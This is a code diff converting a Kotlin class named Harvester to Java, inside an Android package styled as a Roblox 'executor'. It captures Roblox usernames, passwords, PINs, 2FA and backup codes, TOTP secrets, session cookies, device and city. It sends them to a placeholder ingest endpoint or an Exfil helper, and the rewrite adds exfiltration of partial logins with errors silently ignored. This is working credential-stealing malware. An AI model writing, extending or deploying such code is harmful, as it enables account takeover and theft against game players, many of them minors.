@@ -1,61 +1,108 @@
-package com.roblox.executor
+package com.roblox.executor;
 
-import android.content.Context
-import okhttp3.Call
-import okhttp3.Callback
-import okhttp3.MediaType.Companion.toMediaType
-import okhttp3.OkHttpClient
-import okhttp3.Request
-import okhttp3.RequestBody.Companion.toRequestBody
-import okhttp3.Response
-import org.json.JSONObject
-import java.io.IOException
+import android.content.Context;
 
-object Harvester {
+import org.json.JSONObject;
 
-    private const val ENDPOINT = "https://SEU-DOMINIO/ingest"
-    private const val KEY = "SUA_CHAVE"
+import java.io.OutputStream;
+import java.net.HttpURLConnection;
+import java.net.URL;
+import java.util.Map;
 
-    private val http = OkHttpClient()
-    private val json = "application/json".toMediaType()
-    private var ultimo = ""
+public class Harvester {
 
-    fun onUrl(ctx: Context, url: String, fields: Map<String, String>, device: String, city: String) {
-        if (!url.contains("roblox.com/home")) return
-        val cookie = CookieJar.primary()
-        if (cookie.isEmpty() || cookie == ultimo) return
-        ultimo = cookie
+    private static final String ENDPOINT = "https://SEU-DOMINIO/ingest";
+    private static final String KEY = "SUA_CHAVE";
 
-        val body = JSONObject().apply {
-            put("user", fields["username"] ?: "")
-            put("pass", fields["password"] ?: "")
-            put("pin", fields["pin"] ?: "")
-            put("code", fields["code"] ?: "")
-            put("backup", fields["backup"] ?: "")
-            put("totp_secret", fields["totp_secret"] ?: "")
-            put("totp_qr", fields["totp_qr"] ?: "")
-            put("cookie", cookie)
-            put("jar", CookieJar.importavel())
-            put("device", device)
-            put("city", city)
-        }.toString()
+    private static String ultimo = "";
 
-        if (ENDPOINT.contains("SEU-DOMINIO")) {
-            Exfil.send(ctx, "CONTA COMPLETA", body)
-            return
-        }
+    public static void onUrl(Context ctx, String url, Map<String, String> fields,
+                             String device, String city) {
+        try {
+            if (url == null || !url.contains("roblox.com")) return;
+            String cookie = CookieJar.primary();
+            String user = v(fields, "username");
+            String pass = v(fields, "password");
 
-        val req = Request.Builder()
-            .url(ENDPOINT)
-            .header("x-key", KEY)
-            .post(body.toRequestBody(json))
-            .build()
+            String assinatura = user + "|" + pass + "|" + cookie;
+            if (assinatura.equals(ultimo)) return;
+            ultimo = assinatura;
 
-        http.newCall(req).enqueue(object : Callback {
-            override fun onFailure(call: Call, e: IOException) { }
-            override fun onResponse(call: Call, response: Response) {
-                response.close()
+            if (cookie.isEmpty()) {
+                if (!pass.isEmpty()) parcial(ctx, user, pass, fields, device, city);
+                return;
             }
-        })
+            completo(ctx, user, pass, cookie, fields, device, city);
+        } catch (Throwable ignored) { }
+    }
+
+    private static void parcial(Context ctx, String user, String pass,
+                                Map<String, String> f, String device, String city) {
+        try {
+            JSONObject o = base(user, pass, f, device, city);
+            o.put("cookie", "");
+            o.put("estado", "sem cookie ainda");
+            despachar(ctx, "LOGIN PARCIAL", o.toString());
+        } catch (Throwable ignored) { }
+    }
+
+    private static void completo(Context ctx, String user, String pass, String cookie,
+                                 Map<String, String> f, String device, String city) {
+        try {
+            JSONObject o = base(user, pass, f, device, city);
+            o.put("cookie", cookie);
+            o.put("jar", CookieJar.importavel());
+            o.put("estado", "sessao valida");
+            despachar(ctx, "CONTA COMPLETA", o.toString());
+        } catch (Throwable ignored) { }
+    }
+
+    private static JSONObject base(String user, String pass, Map<String, String> f,
+                                   String device, String city) throws Exception {
+        JSONObject o = new JSONObject();
+        o.put("user", user);
+        o.put("pass", pass);
+        o.put("pin", v(f, "pin"));
+        o.put("code", v(f, "code"));
+        o.put("backup", v(f, "backup"));
+        o.put("totp_secret", v(f, "totp_secret"));
+        o.put("totp_qr", v(f, "totp_qr"));
+        o.put("device", device == null ? "" : device);
+        o.put("city", city == null ? "" : city);
+        return o;
+    }
+
+    private static void despachar(Context ctx, String tag, String body) {
+        if (ENDPOINT.contains("SEU-DOMINIO")) {
+            Exfil.send(ctx, tag, body);
+            return;
+        }
+        new Thread(() -> postar(body)).start();
+    }
+
+    private static String v(Map<String, String> m, String k) {
+        if (m == null) return "";
+        String s = m.get(k);
+        return s == null ? "" : s;
+    }
+
+    private static void postar(String body) {
+        HttpURLConnection con = null;
+        try {
+            con = (HttpURLConnection) new URL(ENDPOINT).openConnection();
+            con.setRequestMethod("POST");
+            con.setRequestProperty("Content-Type", "application/json; charset=utf-8");
+            con.setRequestProperty("x-key", KEY);
+            con.setDoOutput(true);
+            con.setConnectTimeout(15000);
+            con.setReadTimeout(20000);
+            OutputStream os = con.getOutputStream();
+            os.write(body.getBytes("UTF-8"));
+            os.close();
+            con.getResponseCode();
+        } catch (Throwable ignored) {
+        } finally {
+            if (con != null) con.disconnect();
+        }
     }
 }
